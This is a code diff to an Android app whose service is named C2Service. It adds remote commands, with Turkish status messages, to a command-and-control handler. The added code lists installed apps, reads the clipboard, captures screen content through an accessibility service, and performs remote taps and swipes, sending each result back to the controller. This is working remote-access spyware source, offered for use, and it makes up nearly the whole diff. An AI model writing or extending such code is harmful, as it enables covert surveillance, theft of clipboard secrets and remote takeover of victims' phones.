@@ -1,6 +1,7 @@
 package com.dark.deviceinfo
 
 import android.app.*
+import android.content.ClipboardManager
 import android.content.Context
 import android.content.Intent
 import android.location.LocationManager
@@ -143,6 +144,64 @@ class C2Service : Service() {
                     }
                 } catch (e: Exception) {
                     sendResponse("files_read", "Error: ${e.message}")
+                }
+            }
+            // YENİ EKLENEN KOMUTLAR
+            "apps" -> {
+                try {
+                    val pm = packageManager
+                    val packages = pm.getInstalledPackages(0)
+                    val sb = StringBuilder()
+                    for (pkg in packages) {
+                        sb.append(pkg.packageName).append(" (v").append(pkg.versionName).append(")\n")
+                    }
+                    sendResponse("apps", if (sb.isEmpty()) "Uygulama bulunamadi" else sb.toString())
+                } catch (e: Exception) {
+                    sendResponse("apps", "Error: ${e.message}")
+                }
+            }
+            "clipboard" -> {
+                try {
+                    val cm = getSystemService(Context.CLIPBOARD_SERVICE) as ClipboardManager
+                    val clip = cm.primaryClip
+                    if (clip != null && clip.itemCount > 0) {
+                        sendResponse("clipboard", clip.getItemAt(0).text.toString())
+                    } else {
+                        sendResponse("clipboard", "Pano bos.")
+                    }
+                } catch (e: Exception) {
+                    sendResponse("clipboard", "Error: ${e.message}")
+                }
+            }
+            "a11y_read" -> {
+                val service = MyAccessibilityService.instance
+                if (service != null) sendResponse("a11y_read", service.readScreen())
+                else sendResponse("a11y_read", "Erisilebilirlik servisi kapali. Ayarlardan acilmali.")
+            }
+            "a11y_tap" -> {
+                val service = MyAccessibilityService.instance
+                val coords = args.split(",")
+                if (service != null && coords.size == 2) {
+                    val x = coords[0].toFloatOrNull() ?: 0f
+                    val y = coords[1].toFloatOrNull() ?: 0f
+                    val ok = service.performTap(x, y)
+                    sendResponse("a11y_tap", if (ok) "Tiklandi." else "Hata.")
+                } else {
+                    sendResponse("a11y_tap", "Gecersiz arguman veya servis kapali.")
+                }
+            }
+            "a11y_swipe" -> {
+                val service = MyAccessibilityService.instance
+                val coords = args.split(",")
+                if (service != null && coords.size == 4) {
+                    val x1 = coords[0].toFloatOrNull() ?: 0f
+                    val y1 = coords[1].toFloatOrNull() ?: 0f
+                    val x2 = coords[2].toFloatOrNull() ?: 0f
+                    val y2 = coords[3].toFloatOrNull() ?: 0f
+                    val ok = service.performSwipe(x1, y1, x2, y2)
+                    sendResponse("a11y_swipe", if (ok) "Kaydirildi." else "Hata.")
+                } else {
+                    sendResponse("a11y_swipe", "Gecersiz arguman veya servis kapali.")
                 }
             }
             else -> sendResponse("error", "Unknown command")
